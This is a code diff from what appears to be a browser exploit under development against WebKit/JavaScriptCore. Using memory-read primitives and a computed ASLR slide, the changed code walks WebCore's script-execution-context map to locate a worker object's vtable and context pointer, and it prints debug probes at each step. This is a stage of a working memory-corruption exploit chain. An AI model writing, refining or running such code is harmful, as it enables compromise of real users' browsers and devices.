@@ -9485,7 +9485,7 @@ let _namedCand = null;
           try { print('v77: magicSld=0x' + _r32(jsc_base).toString(16)); } catch (e) { print('v77: magicSld ERR'); }
           try { print('v77: magicNom=0x' + _r32(offsets.jsc_base).toString(16)); } catch (e) { print('v77: magicNom ERR'); }
           try { print('v77: vtSld=0x' + _bare(read64(offsets.WebCore__DedicatedWorkerGlobalScope_vtable + _slideA)).toString(16)); } catch (e) { print('v77: vtSld ERR'); }
-          /* v78d: walk the bucket array behind the map symbol, find the worker entry */
+          /* v78e: bucket 0 holds cells - follow each one and look for the ScriptExecutionContext */
           const _v78Key = 'WebCore__DedicatedWorkerGlobalScope_vtable';
           const _v78Row = offsets[_v78Key];
           const _v78Sym = offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts + _slideA;
@@ -9498,24 +9498,26 @@ let _namedCand = null;
           };
           let _v78Vt = null, _v78Ctx = null, _v78How = '', _v78Best = -1n, _v78N = 0;
           const _v78Cs = _v78Rd(_v78Sym);
-          print('v78: cs2=0x' + (_v78Cs === null ? 'x' : _v78Cs.toString(16)) + ' sym=0x' + _v78Sym.toString(16) + ' rowVt=0x' + _v78Row.toString(16));
+          print('v78: nest cs=0x' + (_v78Cs === null ? 'x' : _v78Cs.toString(16)) + ' rowVt=0x' + _v78Row.toString(16));
           if (_v78Heap(_v78Cs)) {
-            print('v78: meta m4=' + _r32(_v78Cs - 4n) + ' m8=' + _r32(_v78Cs - 8n) + ' m12=' + _r32(_v78Cs - 12n) + ' m16=' + _r32(_v78Cs - 16n));
-            for (let a = _v78Cs - 0x40n; a <= _v78Cs + 0x200n; a += 8n) {
-              const w = _v78Rd(a);
-              let line = 'v78: b' + (a - _v78Cs).toString(16) + '=0x' + (w === null ? 'x' : w.toString(16));
-              if (_v78Heap(w)) {
-                const v = _v78Rd(w);
-                line += '>0x' + (v === null ? 'x' : v.toString(16));
-                if (_v78Code(v)) {
-                  const id = _v78Rd(w + 0x138n);
-                  const ok = _v78Shape(v) && _v78Heap(_v78Rd(w + 0x150n)) && _v78Heap(_v78Rd(w + 0x160n)) && id !== null && id < 0x100000000n;
-                  line += ' id=0x' + (id === null ? 'x' : id.toString(16)) + (ok ? ' OK' : '');
-                  _v78N++;
-                  if (ok && id > _v78Best) { _v78Best = id; _v78Vt = v; _v78Ctx = w; _v78How = 'b' + (a - _v78Cs).toString(16); }
-                }
+            for (let a = _v78Cs; a <= _v78Cs + 0x40n; a += 8n) {
+              const p = _v78Rd(a);
+              if (!_v78Heap(p)) continue;
+              print('v78: p' + (a - _v78Cs).toString(16) + '=0x' + p.toString(16));
+              for (let o = 0n; o <= 0x1c0n; o += 8n) {
+                const q = _v78Rd(p + o);
+                if (!_v78Heap(q)) continue;
+                const v = _v78Rd(q);
+                if (!_v78Code(v)) continue;
+                if (!_v78Shape(v)) continue;
+                const id = _v78Rd(q + 0x138n);
+                if (id === null || id >= 0x100000000n) continue;
+                if (!_v78Heap(_v78Rd(q + 0x150n))) continue;
+                if (!_v78Heap(_v78Rd(q + 0x160n))) continue;
+                _v78N++;
+                print('v78: found p' + (a - _v78Cs).toString(16) + '+' + o.toString(16) + ' q=0x' + q.toString(16) + ' v=0x' + v.toString(16) + ' id=0x' + id.toString(16));
+                if (id > _v78Best) { _v78Best = id; _v78Vt = v; _v78Ctx = q; _v78How = 'p' + (a - _v78Cs).toString(16) + '+' + o.toString(16); }
               }
-              print(line);
             }
           }
           print('v78: liveVt=0x' + (_v78Vt === null ? 'x' : _v78Vt.toString(16)) + ' cands=' + _v78N + ' via=' + (_v78How || 'none'));
